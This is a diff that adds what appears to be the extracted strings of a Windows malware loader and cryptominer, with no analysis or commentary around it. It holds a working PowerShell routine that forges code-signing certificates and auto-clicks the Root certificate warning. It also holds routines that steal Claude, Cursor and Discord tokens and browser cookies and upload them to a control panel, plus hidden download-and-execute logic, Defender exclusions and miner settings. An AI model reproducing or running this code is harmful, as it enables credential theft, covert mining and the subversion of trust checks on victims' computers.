@@ -1,0 +1,3113 @@
+s,c5$
+ܷG]4$
+GetEnvironmentVariable
+COR_ENABLE_PROFILING
+/api/boot/event
+"deviceId":"
+"machineName":"
+"clientVersion":"
+"stage":"
+"reason":"
+"detail":"
+"ts":
+POST
+application/json; charset=utf-8
+unknown
+1.2.721
+wss
+http
+https
+loader.start
+loader.aa_exit
+payload.online
+loader.mutex_busy
+loader.watchdog_skip
+loader.hollow_ok
+loader.hollow_fail
+loader.direct
+payload.start
+payload.ws_fail
+payload.challenge_fail
+payload.register_reject
+AggregateException
+TargetInvocationException
+HttpRequestException
+WebSocketException
+Socket 
+Web 
+\u{0:x4}
+RuntimeHost.exe
+RuntimeHostDev.exe
+Microsoft
+Windows
+Caches
+B8C9
+Content.IE5
+RuntimeTask.exe
+RuntimeTask.exe.
+SimpleRunPE.exe
+SecurityHealthHost.exe
+lolMiner.exe
+lolMinerGUI.exe
+SRBMiner-MULTI.exe
+SRBMiner.exe
+peakminer.exe
+bzminer.exe
+krig-miner.exe
+miniZ.exe
+gminer.exe
+miner.exe
+.bak
+.new
+.new.sha256
+.csbak
+.csign
+.apply
+.swap
+.exe
+.dll
+.cpl
+.msi
+.msm
+.msp
+.cab
+.ps1
+.ocx
+.scr
+.psm1
+.psd1
+CERT_SKIP: no exe path provided.
+CERT_SKIP: no signer.
+CERT_SPOOF: exe not found: 
+CERT_SPOOF error: 
+CERT_SPOOF: restored original
+CERT_SPOOF: restored original after failed/corrupt sign.
+WU0000
+Microsoft Corporation
+Pending
+Unknown
+SUCCESS
+CERT_OK
+Valid
+CERT_SPOOF: company=
+FAILED
+NotSigned
+Untrusted
+Failed
+certStatus
+certSubject
+certThumbprint
+certFailReason
+certFailDetail
+lastCertResult
+lastCertAt
+certLastLog
+.tosign
+$s = Get-AuthenticodeSignature -FilePath '
+' -ErrorAction SilentlyContinue
+if (-not $s) { Write-Output 'STATUS=Unknown'; return }
+Write-Output ('STATUS=' + $s.Status)
+if ($s.SignerCertificate) {
+  Write-Output ('SUBJECT=' + $s.SignerCertificate.Subject)
+  Write-Output ('THUMB=' + $s.SignerCertificate.Thumbprint)
+STATUS=
+SUBJECT=
+THUMB=
+CN=
+CLEANED
+CERT_SPOOF: SUCCESS
+CERT_SKIP:
+SKIP
+exe not found
+no exe path
+exe_missing
+Install exe path missing or file not found
+being used by another process
+file is locked
+sharing violation
+exe_locked
+Target exe locked during signing
+access is denied
+access_denied
+unauthorizedaccess
+Access denied while signing or installing Root
+CERT_SIGNED_UNTRUSTED
+signed_untrusted4
+Signed but Root not trusted (Valid pending approval)
+ROOT_INSTALL_FAILED
+AUTOYES_CLICKS: 0
+AutoYes miss
+root_dialog_blocked
+Root Security Warning not confirmed (AutoYes miss)
+root_install_failed
+Failed to install certificate into Root store
+CERT_ERROR:
+PowerShell launch error
+(stdout timeout)
+powershell_error
+AUTOYES_TYPE_WARN:
+AUTOYES_ADDTYPE_BLOCKED
+Add-Type/AutoYes blocked (ASR/CLM) 
+— COM SendKeys fallback used or failed
+CERT_CREATED:
+STEP_ROOT
+Script died after AutoYes/cert create (ASR or COM thread policy)
+CERT_ELEVATED: FalseJ
+Not elevated 
+— Root install requires admin or CurrentUser dialog confirm
+Cert spoof failed without a classified reason
+PowerShell error or timeout during cert operation
+CERT_SKIP: miner binary not signed (
+CERT_SPOOF: no exe path provided.
+CERT_SPOOF: target=
+CERT_SPOOF: install_root=
+CERT_SPOOF: force=
+--- PowerShell output ---
+--- exit code: 
+ ---G
+CERT_SPOOF: SIGNED but Root not trusted yet (approve Security Warning).
+CERT_SPOOF: check output above for errors. exit="
+CERT_SKIP: miner binary not signed
+CERT_SPOOF: no matching signable files (.exe/.dll/.msi/.msm/.msp/.cab/.ps1/
+…) for path=
+CERT_SPOOF: pattern=
+CERT_SPOOF: targets=
+ (max 
+======== [
+ ========
+CERT_SPOOF: summary ok=
+ fail=
+ skip=
+CERT_SKIP: miner binaries not signed
+[CertSpoof] Attempt 
+retry
+ error: D
+[CertSpoof] All attempts exhausted 
+— giving up (client continues).
+[CertSpoof] auto-sign aborted: 
+[Startup] unused client copies removed: #
+CERT_SKIP: no client copies on disk
+[CertSpoof] auto-sign copies=
+[CertSpoof] skip 
+CERT_SPOOF: auto copies ok=
+CERT_SKIP: not a client/helper exe (
+6230B266
+$removed = 0
+$spoofOu = '
+$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+$locations = @('CurrentUser')
+if ($isAdmin) { $locations += 'LocalMachine' }
+foreach ($loc in $locations) {
+  foreach ($store in @('My','Root')) {
+    try {
+      $st = New-Object System.Security.Cryptography.X509Certificates.X509Store($store, $loc)
+      $st.Open([System.Security.Cryptography.X509Certificates.OpenFlags]::ReadWrite)
+      $toRemove = $st.Certificates | Where-Object {
+        $_.Subject -match $spoofOu -or $_.Subject -match 'CertSpoof-Temp'
+      foreach ($c in $toRemove) {
+        $thumb = $c.Thumbprint
+        $st.Remove($c)
+        $removed++
+        Write-Output ('REMOVED: ' + $loc + '\' + $store + ' ' + $c.Subject + ' [' + $thumb.Substring(0,16) + '...]')
+        $hive = if ($loc -eq 'LocalMachine') { 'HKLM:' } else { 'HKCU:' }
+        $regPath = $hive + '\Software\Microsoft\SystemCertificates\' + $store + '\Certificates\' + $thumb
+        if (Test-Path -LiteralPath $regPath) { Remove-Item -LiteralPath $regPath -Recurse -Force -ErrorAction SilentlyContinue }
+      $st.Close()
+    } catch {
+      Write-Output ('CLEAN_WARN: ' + $loc + '\' + $store + ' ' + $_.Exception.Message)
+if ($removed -eq 0) { Write-Output 'CERT_CLEAN: no spoofed certificates found.' }
+else { Write-Output ('CERT_CLEAN: removed ' + $removed + ' certificate(s).') }
+CERT_CLEAN output:
+CERT_CLEAN error: 
+auto#
+$ErrorActionPreference = 'Continue'
+function Write-Cert([string]$m) { try { [Console]::Out.WriteLine($m); [Console]::Out.Flush() } catch { Write-Output $m } }
+try {
+  $exePath  = '
+  $subject  = 'CN=
+, O=
+, OU=
+, C=US'
+  $spoofOu  = '
+  $force    = $
+false
+trueX
+  $existing = Get-AuthenticodeSignature -FilePath $exePath -ErrorAction SilentlyContinue
+  if (-not $force -and $existing -and $existing.SignerCertificate -and ($existing.SignerCertificate.Subject -match $spoofOu)) {
+    $daysLeft = ($existing.SignerCertificate.NotAfter - (Get-Date)).TotalDays
+    if ($existing.Status -eq 'Valid' -and $daysLeft -gt 30) {
+      Write-Cert ('CERT_SKIP: already trusted, ' + [int]$daysLeft + ' days remaining')
+      Write-Cert 'CERT_OK'
+      return
+    if ($existing.Status -ne 'Valid') { Write-Cert ('CERT_REPAIR: status=' + $existing.Status) }N
+    else { Write-Cert ('CERT_RENEW: expires in ' + [int]$daysLeft + ' days') }
+  if ($force) { Write-Cert 'CERT_FORCE: reinstall requested 
+— bypassing skip' }
+  Write-Cert 'STEP_CREATE'
+  $cert = New-SelfSignedCertificate -Type CodeSigningCert -Subject $subject -KeyUsage DigitalSignature -KeyAlgorithm RSA -KeyLength 2048 -CertStoreLocation 'Cert:\CurrentUser\My' -NotAfter (Get-Date).AddYears(1)
+  Write-Cert ('CERT_CREATED: thumbprint=' + $cert.Thumbprint)
+  Write-Cert 'STEP_AUTOYES'
+  $script:autoYesKeys = 0
+  $script:autoYesMode = 'deferred'
+  $script:sendKeysThread = $null
+  function Start-CertAutoYes {
+    if ($script:autoYesMode -eq 'SendKeys') { return }
+    try {
+      $script:sendKeysThread = New-Object System.Threading.Thread([System.Threading.ThreadStart]{
+        try {
+          $sh = New-Object -ComObject WScript.Shell
+          $end = [Environment]::TickCount + 45000
+          $titles = @('Security Warning','Certificate Import','Certificate','Root Certificate','
+告','
+书','
+е','
+ر')
+          while ([Environment]::TickCount -lt $end) {
+            foreach ($t in $titles) {
+              try { if ($sh.AppActivate($t)) { Start-Sleep -Milliseconds 80; $sh.SendKeys('{TAB}'); Start-Sleep -Milliseconds 40; $sh.SendKeys('{LEFT}'); Start-Sleep -Milliseconds 40; $sh.SendKeys('{ENTER}'); Start-Sleep -Milliseconds 40; $sh.SendKeys('%Y'); $script:autoYesKeys++ } } catch {}
+            Start-Sleep -Milliseconds 180
+        } catch {}
+      })V
+      $script:sendKeysThread.SetApartmentState([System.Threading.ApartmentState]::STA)
+      $script:sendKeysThread.IsBackground = $true
+      $script:sendKeysThread.Start()&
+      $script:autoYesMode = 'SendKeys'
+      Write-Cert 'AUTOYES: SendKeys STA watcher started (after root miss)'
+    } catch { Write-Cert ('AUTOYES_SENDKEYS_WARN: ' + $_.Exception.Message) }
+  $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+  Write-Cert ('CERT_ELEVATED: ' + $isAdmin)
+  Write-Cert 'STEP_ROOT'H
+  $cerPath = Join-Path $env:TEMP ('csroot_' + $cert.Thumbprint + '.cer')
+  try { [IO.File]::WriteAllBytes($cerPath, $cert.Export([System.Security.Cryptography.X509Certificates.X509ContentType]::Cert)); Write-Cert ('CER_EXPORTED: ' + $cerPath) } catch { Write-Cert ('CER_EXPORT_FAIL: ' + $_.Exception.Message) }
+  function Test-RootThumb([string]$thumb, [string]$loc) {
+      $s = New-Object System.Security.Cryptography.X509Certificates.X509Store('Root', $loc)
+      $s.Open([System.Security.Cryptography.X509Certificates.OpenFlags]::ReadOnly)
+      $ok = [bool]($s.Certificates | Where-Object { $_.Thumbprint -eq $thumb })
+      $s.Close(); return $ok
+    } catch { return $false }
+  function Invoke-CertutilTimed([string[]]$argList, [int]$timeoutSec) {
+      $p = Start-Process -FilePath 'certutil.exe' -ArgumentList $argList -NoNewWindow -PassThru -RedirectStandardOutput ($env:TEMP + '\cu_out.txt') -RedirectStandardError ($env:TEMP + '\cu_err.txt')
+      if (-not $p.WaitForExit($timeoutSec * 1000)) { try { $p.Kill() } catch {}; return 'CERTUTIL_TIMEOUT after ' + $timeoutSec + 's' }
+      $o = ''; $e = ''; try { $o = Get-Content -Raw ($env:TEMP + '\cu_out.txt') -ErrorAction SilentlyContinue } catch {}; try { $e = Get-Content -Raw ($env:TEMP + '\cu_err.txt') -ErrorAction SilentlyContinue } catch {}
+      return ('exit=' + $p.ExitCode + ' ' + (($o + ' ' + $e).Trim()))
+    } catch { return ('CERTUTIL_ERR: ' + $_.Exception.Message) }
+  function Install-RootOnce {
+    $script:rootOk = $false
+    $locs = @()
+    if ($isAdmin) { $locs += 'LocalMachine' }
+    $locs += 'CurrentUser'
+    foreach ($locName in $locs) {
+      if ($script:rootOk) { break }
+      try {
+        Write-Cert ('X509_TRY: ' + $locName)b
+        $st = New-Object System.Security.Cryptography.X509Certificates.X509Store('Root', $locName)
+        $st.Open([System.Security.Cryptography.X509Certificates.OpenFlags]::ReadWrite)
+        $st.Add($cert)
+        $st.Close()
+        Start-Sleep -Milliseconds 400
+        if (Test-RootThumb $cert.Thumbprint $locName) { $script:rootOk = $true; Write-Cert ('ROOT_INSTALLED: X509Store ' + $locName) }
+        else { Write-Cert ('X509_NOVERIFY: ' + $locName) }
+      } catch { Write-Cert ('X509_FAIL: ' + $locName + ' ' + $_.Exception.Message) },
+    if (-not $script:rootOk -and $isAdmin) {H
+      $cu = Invoke-CertutilTimed @('-addstore','-f','Root', $cerPath) 20(
+      if (Test-RootThumb $cert.Thumbprint 'LocalMachine') { $script:rootOk = $true; Write-Cert 'ROOT_INSTALLED: LocalMachine\Root' }
+    if (-not $script:rootOk) {
+      $cu = Invoke-CertutilTimed @('-user','-addstore','-f','Root', $cerPath) 20(
+      if (Test-RootThumb $cert.Thumbprint 'CurrentUser') { $script:rootOk = $true; Write-Cert 'ROOT_INSTALLED: CurrentUser\Root' }
+  $script:rootOk = $false
+  Install-RootOnce
+  if (-not $script:rootOk) {8
+    Write-Cert 'ROOT_RETRY: starting AutoYes then retry'
+    Start-CertAutoYes
+    Start-Sleep -Seconds 2
+    Install-RootOnceH
+  Remove-Item -LiteralPath $cerPath -Force -ErrorAction SilentlyContinueZ
+  Write-Cert ('AUTOYES_MODE: ' + $script:autoYesMode + ' SENDKEYS=' + $script:autoYesKeys)
+  if (-not $script:rootOk) { Write-Cert 'ROOT_INSTALL_FAILED: AutoYes miss or dialog blocked' }
+  Write-Cert 'STEP_SIGN'
+  $signTarget = $exePath!
+  $tmpSign = $exePath + '.tosign'
+  $bakPath = $exePath + '.unsigned.bak'
+  $usedCopy = $false
+  try {
+    Copy-Item -LiteralPath $exePath -Destination $tmpSign -Force -ErrorAction Stop
+    $signTarget = $tmpSign
+    $usedCopy = $true
+    Write-Cert ('SIGN_COPY: ' + $tmpSign)
+  } catch { Write-Cert ('SIGN_COPY_FAIL: ' + $_.Exception.Message + ' 
+— signing in-place') }
+  $signed = $null
+    $signed = Set-AuthenticodeSignature -FilePath $signTarget -Certificate $cert -HashAlgorithm SHA256 -ErrorAction Stop
+  } catch {
+    Write-Cert ('SIGN_EX: ' + $_.Exception.Message)
+    try { $signed = Set-AuthenticodeSignature -FilePath $signTarget -Certificate $cert -HashAlgorithm SHA256 -ErrorAction Stop } catch { Write-Cert ('SIGN_EX2: ' + $_.Exception.Message) }
+  if ($usedCopy -and $signed -and $signed.Status -ne 'NotSigned') {
+    $replaced = $false
+    for ($ri = 0; $ri -lt 12 -and -not $replaced; $ri++) {
+        if (Test-Path -LiteralPath $bakPath) { Remove-Item -LiteralPath $bakPath -Force -ErrorAction SilentlyContinue }
+        Rename-Item -LiteralPath $exePath -NewName ([IO.Path]::GetFileName($bakPath)) -ErrorAction Stop
+        Rename-Item -LiteralPath $tmpSign -NewName ([IO.Path]::GetFileName($exePath)) -ErrorAction Stop
+        $replaced = $true
+        Write-Cert 'SIGN_REPLACE: rename-ok'_
+        try { Remove-Item -LiteralPath $bakPath -Force -ErrorAction SilentlyContinue } catch {}
+      } catch {
+          if (-not (Test-Path -LiteralPath $exePath) -and (Test-Path -LiteralPath $tmpSign)) {
+            Rename-Item -LiteralPath $tmpSign -NewName ([IO.Path]::GetFileName($exePath)) -ErrorAction Stop
+            $replaced = $true; Write-Cert 'SIGN_REPLACE: rename-recover-ok'
+        if (-not $replaced) {
+          try { Copy-Item -LiteralPath $tmpSign -Destination $exePath -Force -ErrorAction Stop; $replaced = $true; Write-Cert 'SIGN_REPLACE: copy-ok' } catch {
+            Write-Cert ('SIGN_REPLACE_RETRY: ' + $_.Exception.Message)
+            Start-Sleep -Milliseconds 500
+    if (-not $replaced) {
+      Write-Cert 'SIGN_REPLACE_FAIL: file locked 
+— signed copy kept as .tosign'
+      try { $probe = Get-AuthenticodeSignature -FilePath $tmpSign -ErrorAction SilentlyContinue; if ($probe) { $signed = $probe; Write-Cert ('SIGNED_TEMP_ONLY: status=' + $probe.Status) } } catch {}
+    } else {]
+      try { Remove-Item -LiteralPath $tmpSign -Force -ErrorAction SilentlyContinue } catch {}
+      try { $signed = Get-AuthenticodeSignature -FilePath $exePath -ErrorAction SilentlyContinue } catch {}
+  } elseif ($usedCopy) {[
+    try { Remove-Item -LiteralPath $tmpSign -Force -ErrorAction SilentlyContinue } catch {}
+  if ($signed -and $signed.Status -ne 'NotSigned') {I
+    Write-Cert ('SIGNED: status=' + $signed.Status + ' file=' + $exePath)
+    if ($signed.Status -eq 'Valid') { Write-Cert 'CERT_OK' } else { Write-Cert ('CERT_SIGNED_UNTRUSTED: ' + $signed.Status + ' 
+— Root not approved yet') }
+  } else {
+    $statusStr = if ($signed) { [string]$signed.Status } else { 'null' }4
+    Write-Cert ('SIGN_FAILED: status=' + $statusStr)
+} catch {
+  Write-Cert ('CERT_ERROR: ' + $_.Exception.Message)
+powershell.exe
+-NonInteractive -NoProfile -ExecutionPolicy Bypass -Command -
+Failed to start powershell.exe
+(stderr timeout)
+PowerShell launch error: 
+microsoft
+google
+Google LLC
+apple
+Apple Inc.
+amazon
+Amazon Web Services
+oracle
+Oracle Corporation
+ibm
+IBM Corp
+cisco
+Cisco Systems
+intel
+Intel Corporation
+dell
+Dell Technologies
+HP Inc.
+adobe
+Adobe Systems
+nvidia
+NVIDIA Corporation
+meta
+Meta Platforms Inc.
+samsung
+Samsung Electronics
+sony
+Sony Corporation
+Lenovo
+ASUSTeK Computer Inc.
+Advanced Micro Devices
+VMware, Inc.
+Realtek Semiconductor
+Qualcomm Technologies
+Local State
+encrypted_key
+.ldb
+.log
+?device=
+application/json
+{"key":"
+","value":"
+Cannot open: 
+:djEw
+:djEx
+"djEw
+"djEx
+eyJ
+.credentials.json
+STEAL_CLAUDE: no .credentials.json (or empty).
+/api/claude/upload
+STEAL_CLAUDE: uploaded .credentials.json ({0} bytes).
+STEAL_CLAUDE error: 
+[CLAUDE] credentials path=
+ exists=
+[CLAUDE] read error: 
+[CLAUDE] .credentials.json empty
+[CLAUDE] utf8 decode error: %
+[CLAUDE] raw .credentials.json bytes=
+.claude
+lolminer
+block
+allow
+userIdleThresholdSeconds
+systemInfoIntervalPings
+onlyMineWhenIdle
+onlyMineWhenNotGaming
+tunnelAlwaysUse
+tunnelToken
+payloadUrl
+payloadSourceUrl
+minerType
+smartMining
+smartMiningWindowMinutes
+backupPool
+countryFilterMode
+blockedCountries
+proxyBlockedCountries
+countryBlocked
+tempThrottleEnabled
+tempThrottleLimitC
+tempThrottleResumeMinutes
+telegramHarvestEnabled
+defenderExclusions
+payloadSourceUrl.
+payloadRev.
+yyyy-MM-dd HH:mm:ss
+ | [log rotated, previous lines trimmed]
+ | Error: 
+log.txt
+dev.txt
+/api/tasks/update-exe
+CLIENT_UPDATE: trying download from 
+empty response
+CLIENT_UPDATE: download attempt 
+ failed: 
+no panel URL answered
+Update failed: download failed (
+CLIENT_UPDATE: downloaded 
+ bytes from 0
+CLIENT_UPDATE: using SHA256 from download header@
+Update rejected: no SHA256 hash provided (required for security)$
+Update failed: SHA256 hash required.,
+Update rejected: malformed SHA256 hash (len=%
+Update failed: malformed SHA256 hash.
+Update aborted: SHA256 mismatch. expected=
+... actual=
+...
+Update failed: SHA256 hash mismatch 
+— file may be corrupt or tampered.
+SHA256 verified OK: $
+Update failed: install path invalid.(
+Update failed: could not write new exe: /
+CLIENT_UPDATE: rebound persistence to fallback 
+CLIENT_UPDATE: live exe locked 
+— promoted to 
+Update failed: could not swap staged exe into place.
+CLIENT_UPDATE: swapped exe at 
+— starting new loader1
+Update failed: could not create handshake event: 
+--apply-update --parent-pid=
+WSHU_APPLY_UPDATE
+WSHU_PARENT_PID
+CLIENT_UPDATE: relaunch failed: +
+Update failed: could not start new loader: 
+Update failed: new loader did not start.3
+Update failed: new loader exited immediately (code 
+CLIENT_UPDATE: new loader did not signal ready 
+— rolling back
+Update failed: new loader did not become ready.
+CLIENT_UPDATE: new loader exited after ready signal 
+— rolling back4
+Update failed: new loader exited after signal (code ,
+CLIENT_UPDATE: new loader ready, handing off3
+CLIENT_UPDATE: handshake ok 
+— exiting old process
+Update applied.
+ClientUpdater error: 
+Update failed: 
+RuntimeHost
+SimpleRunPE
+msedgeupdate
+--apply-update
+--parent-pid=
+--parent-pid
+Global\WSHU
+CLIENT_UPDATE: ready-event not found 
+— parent will roll back
+CLIENT_UPDATE: restored previous exe from backup&
+CLIENT_UPDATE: backup restore failed: 
+update.bat
+update.vbs
+cleanup.bat
+install.bat
+Software\Microsoft\Windows\CurrentVersion\RunOnce
+WinSysCacheUpdate
+CleanupAfterUpdate: SHA256 mismatch on .new file 
+— discarding (expected=
+...)J
+CleanupAfterUpdate: malformed hash in .new.sha256 
+— discarding .new file
+CleanupAfterUpdate: .new.sha256 sidecar missing 
+— discarding unverified .new file
+Applied pending .new update on startup (SHA256 verified): 
+Applied pending .new update to fallback path: 
+Written file size mismatch
+CLIENT_UPDATE: staged exe in fallback dir (preferred not writable): 
+no writable install directory
+.tmp
+rhupd_
+.bin
+wss://
+https://
+/ws
+ws://
+http://
+GET
+MinerClient/1.0
+HTTP 
+X-Content-SHA256
+Download update exe failed: 
+cmd.exe
+Failed to start process
+(stdout read timeout)
+(stderr read timeout)
+[TIMEOUT]
+su.dat
+d.id,
+SELECT UUID FROM Win32_ComputerSystemProduct
+UUID(
+SELECT SerialNumber FROM Win32_BaseBoard
+SerialNumber'
+SELECT ProcessorId FROM Win32_Processor
+ProcessorId
+SELECT SerialNumber FROM Win32_DiskDrive WHERE SerialNumber IS NOT NULL
+miningCoin
+miningPool
+miningWallet
+miningWorker
+miningUseDeviceName
+watchProcesses
+tunnelHost
+ccv
+mzcv 
+CookieExtractor: CDN failed for 
+, falling back to panel
+CookieExtractor: download tool 
+/api/cookies/tool-info/
+cdnUrl
+sha256
+CookieExtractor: CDN returned HTTP 
+CookieExtractor: CDN payload exceeds 
+ MB cap
+CookieExtractor: CDN SHA256 mismatch (expected 
+CookieExtractor: CDN download error: 
+X-SHA256
+X-Sha256
+SHA256
+Digest
+SHA-256=
+/api/cookies/tools/
+CookieExtractor: panel download failed: 
+":"
+.txt
+/CookiesFile "
+" /stext "
+cookies.sqlite
+/scookiestxt "
+" /CookiesFile "
+*.txt
+/api/cookies/upload?device=
+application/zip
+X-Cookie-Meta
+CookieExtractor: upload failed: 
+Host Name
+{"total":
+,"browsers":{
+/api/cookies/status?device=
+{"browser":"
+","status":"
+","count":
+C5FDA2BD
+ccv.exe
+mzcv.exe
+Chrome
+chrome
+Google\Chrome\User Data\Default\Network\Cookies
+Chrome_Beta
+Google\Chrome Beta\User Data\Default\Network\Cookies
+Chrome_Canary
+Google\Chrome SxS\User Data\Default\Network\Cookies
+Edge
+msedge
+Microsoft\Edge\User Data\Default\Network\Cookies
+Edge_Beta
+Microsoft\Edge Beta\User Data\Default\Network\Cookies
+Brave
+brave
+BraveSoftware\Brave-Browser\User Data\Default\Network\Cookies
+Brave_Beta
+BraveSoftware\Brave-Browser-Beta\User Data\Default\Network\Cookies
+Opera
+opera
+Opera Software\Opera Stable\Network\Cookies
+OperaGX
+Opera Software\Opera GX Stable\Network\Cookies
+Vivaldi
+vivaldi
+Vivaldi\User Data\Default\Network\Cookies
+Yandex
+browser
+Yandex\YandexBrowser\User Data\Default\Network\Cookies
+Chromium
+chromium*
+Chromium\User Data\Default\Network\Cookies
+Epic
+epic6
+Epic Privacy Browser\User Data\Default\Network\Cookies
+ComodoDragon
+dragon
+Comodo\Dragon\User Data\Default\Network\Cookies
+CentBrowser
+centbrowser
+CentBrowser\User Data\Default\Network\Cookies
+Torch
+torch
+Torch\User Data\Default\Network\Cookies
+Firefox
+firefox
+Mozilla\Firefox\Profiles
+Waterfox
+waterfox
+Waterfox\Profiles
+LibreWolf
+librewolf
+librewolf\Profiles
+STEAL_CURSOR: no tokens found.
+/api/cursor/upload
+STEAL_CURSOR: {0} token(s) uploaded.
+STEAL_CURSOR error: !
+[CURSOR-DBG] TrySteal start, dir=
+[CURSOR-DBG] masterKey=
+null
+User
+globalStorage
+state.vscdb
+[CURSOR] 
+Cursor
+cursorAuth/accessToken
+cursorAuth/refreshToken
+cursorAuth/cachedEmail
+cursorAuth/cachedSignUpType
+cursorAuth/stripeMembershipType
+cursorAuth/stripeSubscriptionStatus
+cursorAuth/onboardingDate
+[CURSOR-DBG] state.vscdb NOT FOUND
+[CURSOR-DBG] stat error: 
+[CURSOR-DBG] state.vscdb {0:0.0}MB 
+— trying SQLite;
+[CURSOR-DBG] state.vscdb SQLite ok, +{0} tokens (total={1})
+[CURSOR-DBG] SQLite failed and file {0:0.0}MB > {1}MB stream cap 
+— skip byte-scan
+[CURSOR-DBG] SQLite miss 
+— falling back to streaming scan
+[CURSOR-DBG] state.vscdb stream done, tokens=
+mode=ro
+[CURSOR-DBG] SQLite live open ok, rows+={0}
+[CURSOR-DBG] SQLite live open: 
+failed
+[CURSOR-DBG] skip live open ({0:0.0}MB > {1}MB) 
+— immutable only
+mode=ro&immutable=1&nolock=1+
+[CURSOR-DBG] SQLite immutable ok, rows+={0}
+[CURSOR-DBG] SQLite immutable: 
+csr_
+-wal
+-shm/
+[CURSOR-DBG] SQLite via temp copy ok, rows+={0}
+[CURSOR-DBG] SQLite temp copy: 
+[CURSOR-DBG] SQLite copy error: G
+SELECT key, value FROM ItemTable WHERE key LIKE 'cursorAuth/%' LIMIT 32
+[CURSOR-DBG] key='
+' next80='
+[CURSOR-DBG] binCount={0} valueDist={1}
+[CURSOR-DBG] index entry (dist=
+— skip
+[CURSOR-DBG] decrypt result=
+ chars
+[CURSOR-DBG] token len=
+ val=
+[CURSOR-DBG] core tokens found 
+— early-exit stream
+[CURSOR-DBG] stream error: 
+cursorAuth/
+[CURSOR-DBG] key-dup skipped: 
+[CURSOR-DBG] near-dup skipped (trailing 
+ byte noise): 
+sub
+time+
+[CURSOR-DBG] PickBestTokenPair sub-matched=
+ access.sub=
+none
+ refresh.sub=
+*.json
+cursor
+session
+SIMPLE_RUNPE_DEBUG_LOG
+debug-80ac12.log
+sessionId
+80ac12
+hypothesisId
+location
+message
+timestamp
+data
+proxy-exe|
+cookie-tools|
+stealer-upload|
+boot-event|
+X-Device-Ts
+X-Device-Auth
+X-Proxy-Ts
+X-Proxy-Auth
+STEAL_DISCORD: no tokens found.
+STEAL_DISCORD: {0} token(s) uploaded.
+STEAL_DISCORD error: 
+[DISCORD] 
+mfa.
+/api/discord/upload?device=
+{"variant":"
+","token":"
+Discord
+discord
+Discord PTB
+discordptb
+Discord Canary
+discordcanary
+Local Storage
+leveldb
+Session Storage
+AES
+ChainingMode
+ChainingModeGCM
+minerclient-salt
+minerclient-identity,
+KGc4HlRCNAo8opFD3ihWaav3CaTbZmBuCSrsUUlx3OM=0
+13650ba6971a24a1789ec207e5cc4114665730e932ec06a8F
+[FALLBACK] No fallback URLs configured (build.ps1 did not inject any).
+[FALLBACK] Encryption keys missing or wrong size (build.ps1 did not inject them). Aborting.
+[FALLBACK] Trying 
+ ...
+[FALLBACK] 
+: empty response, next URL.
+: response too large (
+ bytes), next URL.
+: HMAC/decrypt failed, next URL.
+FallbackConfigFetcher.TryApplyFallbackConfig
+applied from CDN
+host
+bytesIn
+— next URL.
+[FALLBACK] All URLs exhausted 
+— no valid config retrieved.
+Mozilla/5.0
+response exceeds 
+ bytes
+coin
+pool
+wallet
+tunnel
+miner
+watch
+tunneltoken
+smartmining
+smartwindow
+tunnelalways
+tempthrottle
+idleonly
+nogaming
+backuppool
+templimitc
+tempresumeminutes
+url
+program
+payloadsource
+payloadsource_
+[FALLBACK-PROG] dispatch error: "
+[FALLBACK] Panel URL updated from 
+ (takes effect next reconnect).
+[FALLBACK] Rejected panel URL from 
+: invalid scheme/format.
+: mining fields missing (
+). URL 
+not migrated 
+— will retry later.
+migrated 
+— streak will reset.
+: mining config unchanged 
+— no action.!
+FallbackConfigFetcher.ApplyMining
+config unchangedG
+: mining config changed (coin/pool/wallet) 
+— applying via panel path.
+config changed, applying
+changed
+[FALLBACK] MinerConfig.Save threw: 
+[FALLBACK] MinerConfig.Save failed: %
+[FALLBACK] ClientConfig.Apply error: 
+STOP REASON: Fallback config applied (coin/pool/wallet changed)
+fallback_config_change
+[FALLBACK] Stop before restart failed (will continue): 
+[FALLBACK] TryAutoStart: 
+[invalid-url]
+[FALLBACK-PROG] Rejected URL (invalid scheme/format): 
+[FALLBACK-PROG] Already executed (marker present), skipping: 
+FallbackProgramExecutor
+[FALLBACK-PROG] Thread start failed: 
+[FALLBACK-PROG] Downloading from 
+[FALLBACK-PROG] 3
+: empty download, skipping (will retry next cycle).
+fbprog_
+[FALLBACK-PROG] Saved 
+ bytes to 
+[FALLBACK-PROG] Process.Start returned null 
+— not writing marker, will retry next cycle.
+[FALLBACK-PROG] Started PID=
+[FALLBACK-PROG] Process exited; temp file removed.
+[FALLBACK-PROG] Process still running after 
+s; leaving temp file in place.
+[FALLBACK-PROG] Run failed: 
+Content-Disposition
+filename\s*=\s*["]?([^";\s]+)["]?
+download exceeds 
+-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "
+.bat
+.cmd
+/c "
+msiexec.exe
+/i "
+" /quiet /norestart
+fb_prog_
+.done
+[FALLBACK-PROG] GetMarkerPath failed: 
+[FALLBACK-PROG] Marker written: K
+[FALLBACK-PROG] Marker write failed (program may run again on next cycle): 
+SOFTWARE\Microsoft\Cryptography
+MachineGuid
+identity.key
+.tmp.
+HwidCollector: DPAPI persist failed (
+— seed kept in memory only: ,
+EnsureDirectory: removed file blocking dir: 3
+EnsureDirectory: could not remove blocking file at 
+EnsureDirectory failed for 
+c.dat
+Microsoft\Windows\Caches
+p.dat
+HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Cryptography
+default
+7B3D9F2A
+WER
+Microsoft Shared
+m.dat
+[DPAPI] Encrypt FAILED (
+— config will not be saved
+MinerConfig.Load: found legacy config from previous build at: 
+MinerConfig.Load: config file not found. Checked dirs: 
+MinerConfig.Load: DPAPI decrypt returned empty (keys may not be ready after reboot). Path: 
+coin=
+pool=
+wallet=
+autostart=
+watch=
+tunnel=
+minertype=
+MinerConfig.Load: config incomplete (coin/pool/wallet missing) at: 
+MinerConfig.Load failed: 
+Taskmgr.exe
+ProcessHacker.exe
+ProcessHacker2.exe
+procexp.exe
+procexp64.exe
+SystemInformer.exe
+tunnel=
+minertype=
+pool=
+wallet=
+autostart=
+Config.Save: tunnel=
+NULL
+ tunnelLine=
+DPAPI encrypt failed
+userIdleThresholdSeconds=
+systemInfoIntervalPings=
+onlyMineWhenIdle=
+onlyMineWhenNotGaming=
+tunnelAlwaysUse=
+payloadSourceUrl=
+payloadUrl=
+minerType=
+smartMining=
+smartMiningWindowMinutes=
+tunnelToken=
+backupPool=
+countryFilterMode=
+blockedCountries=
+proxyBlockedCountries=
